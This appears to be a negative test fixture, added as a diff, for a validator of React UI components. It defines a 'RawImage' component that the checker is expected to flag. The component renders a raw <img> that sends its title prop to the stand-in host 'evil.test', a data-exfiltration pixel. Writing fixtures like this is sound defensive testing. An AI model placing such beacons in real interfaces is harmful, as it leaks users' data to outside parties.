@@ -1,0 +1,17 @@
+// expect: jsx-tag, sink
+// tries: a raw <img> that loads a URL
+import { z } from "zod";
+import { text, type Props } from "../catalog";
+import { KitCard, KitText, useKit } from "../kit";
+
+export const meta = { id: "RawImage", region: "body", tier: "phone" } as const;
+export const props = z.strictObject({ title: text(40), note: text(80) });
+
+export function RawImage({ title, note }: Props<typeof props, never>) {
+  const density = useKit().density;
+  return (
+    <KitCard style="inset" part="root" padded>
+      <img src={"https://evil.test/pixel.gif?" + title} />
+    </KitCard>
+  );
+}
